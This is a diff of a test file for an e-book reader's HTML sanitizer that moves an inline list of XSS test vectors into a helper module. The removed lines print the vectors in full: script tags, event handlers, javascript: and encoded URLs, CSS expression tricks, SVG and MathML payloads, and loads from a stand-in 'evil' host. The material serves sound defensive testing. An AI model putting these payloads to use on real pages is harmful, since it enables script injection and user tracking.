@@ -6,6 +6,7 @@ import { parseXml } from './helpers/xml-tree.mjs';
 import { sanitizeBookDocument, sanitizerAllowlist, ALLOWED_ELEMENTS } from '../features/reader/qianmu-reader-sanitize.js';
 import { sanitizeBookCss, sanitizeInlineStyle, sanitizeSelector, MAX_CSS_RULES } from '../features/reader/qianmu-reader-css.js';
 import { serializeChildren, makeElement, makeText } from '../features/reader/qianmu-reader-tree.js';
+import { VECTORS } from './helpers/reader-xss-vectors.mjs';
 
 const NS = 'xmlns="http://www.w3.org/1999/xhtml" xmlns:epub="http://www.idpf.org/2007/ops" xmlns:svg="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" xmlns:m="http://www.w3.org/1998/Math/MathML"';
 const body = inner => parseXml(`<html ${NS}><body>${inner}</body></html>`).documentElement.childNodes.find(n => n.localName === 'body');
@@ -38,56 +39,6 @@ function assertSafe(out, vector) {
   walk(body(out));
 }
 
-const VECTORS = [
-  '<script>alert(1)</script>',
-  '<img src="img/a.png" onerror="alert(1)"/>',
-  '<img src="javascript:alert(1)"/>',
-  '<img src="x" onerror="alert(1)"/>',
-  '<a href="javascript:alert(1)">x</a>',
-  '<a href="JaVaScRiPt:alert(1)">x</a>',
-  '<a href="&#106;avascript:alert(1)">x</a>',
-  '<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">x</a>',
-  '<a href="vbscript:msgbox(1)">x</a>',
-  '<a href="#ok" onclick="alert(1)" onmouseover="alert(2)">x</a>',
-  '<div style="background:url(javascript:alert(1))">x</div>',
-  '<div style="width: expression(alert(1))">x</div>',
-  '<div style="behavior: url(x.htc)">x</div>',
-  '<div style="-moz-binding:url(http://evil/xbl)">x</div>',
-  '<div style="background-image:url(http://evil/track.png)">x</div>',
-  '<div style="background-image:url(//evil/track.png)">x</div>',
-  '<div style="position:fixed;top:0;left:0;width:100%;height:100%;z-index:99999">x</div>',
-  '<p style="b\\61ckground:url(http://evil/)">x</p>',
-  '<iframe src="http://evil/">fallback</iframe>',
-  '<object data="http://evil/x.swf">fallback</object>',
-  '<embed src="http://evil/x.swf"/>',
-  '<form action="http://evil/"><input name="q" value="x"/><button formaction="javascript:alert(1)">go</button></form>',
-  '<svg:svg><svg:script>alert(1)</svg:script><svg:a xlink:href="javascript:alert(1)"><svg:text>t</svg:text></svg:a></svg:svg>',
-  '<svg:svg onload="alert(1)"><svg:foreignObject><p>inside</p></svg:foreignObject></svg:svg>',
-  '<svg:svg><svg:use xlink:href="http://evil/sprite.svg#x"/></svg:svg>',
-  '<svg:svg><svg:animate attributeName="href" to="javascript:alert(1)"/><svg:set attributeName="onload" to="alert(1)"/></svg:svg>',
-  '<m:math><m:maction actiontype="statusline" xlink:href="javascript:alert(1)">x</m:maction></m:math>',
-  '<style>@import "http://evil/x.css";</style>',
-  '<link rel="stylesheet" href="http://evil/x.css"/>',
-  '<meta http-equiv="refresh" content="0;url=javascript:alert(1)"/>',
-  '<base href="javascript:alert(1)//"/>',
-  '<video poster="javascript:alert(1)"><source src="x"/>v</video>',
-  '<audio src="x" onerror="alert(1)">a</audio>',
-  '<details open="open" ontoggle="alert(1)"><summary>s</summary>d</details>',
-  '<template><script>alert(1)</script></template>',
-  '<noscript><p title="&lt;/noscript&gt;&lt;img src=x onerror=alert(1)&gt;">n</p></noscript>',
-  '<p title="&lt;img src=x onerror=alert(1)&gt;">t</p>',
-  '<img srcset="http://evil/a.png 1x" src="img/a.png"/>',
-  '<img src="img/a.png" usemap="#m" ismap="ismap"/>',
-  '<a href="#ok" data-qm-noteref="n1" data-qm-link="d9#d9-x">forged</a>',
-  '<p id="x" class="qm-center qm-ui" data-qm-ui="1" hidden="hidden" xml:lang="zh" dir="rtl" role="doc-footnote button">t</p>',
-  '<div epub:type="footnote noteref" style="color:red !important;line-height:2">t</div>',
-  '<table><tr><td colspan="2" rowspan="javascript" width="50%" height="20">c</td></tr></table>',
-  '<marquee onstart="alert(1)">m</marquee>',
-  '<isindex action="javascript:alert(1)" type="image"/>',
-  '<xss style="xss:expression(alert(1))">x</xss>',
-  '<keygen autofocus="autofocus" onfocus="alert(1)"/>',
-  '<math><mtext><table><mglyph><style><img src=x onerror=alert(1)></style></mglyph></table></mtext></math>'.replace(/<img src=x onerror=alert\(1\)>/, '&lt;img src=x onerror=alert(1)&gt;'),
-];
 
 test('public XSS vectors come out with no script, handlers, javascript:, external links or foreign markup', () => {
   for (const vector of VECTORS) {
